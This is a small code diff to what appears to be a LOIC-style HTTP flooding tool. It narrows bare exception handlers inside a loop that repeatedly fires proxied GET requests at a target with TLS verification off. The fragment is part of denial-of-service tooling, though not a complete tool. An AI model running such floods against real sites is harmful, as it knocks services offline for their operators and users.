@@ -37,9 +37,9 @@ def ionize(self, target, rounds, proxy):
             try:
                 r = requests.get(target, headers=headers, proxies=proxyD, verify=False)
                 print("[Info] [AI] [LOIC] Firing 'pulse' ["+str(n)+"] -> [HIT!]")
-            except:
+            except requests.RequestException:
                 print("[Error] [AI] LOIC: Failed to engage with 'pulse' ["+str(n)+"]")
-    except:
+    except Exception:  # was: bare except
         print("[Error] [AI] [LOIC] Failing to engage... -> Is still target online? -> [Checking!]")
 
 class LOIC(object):
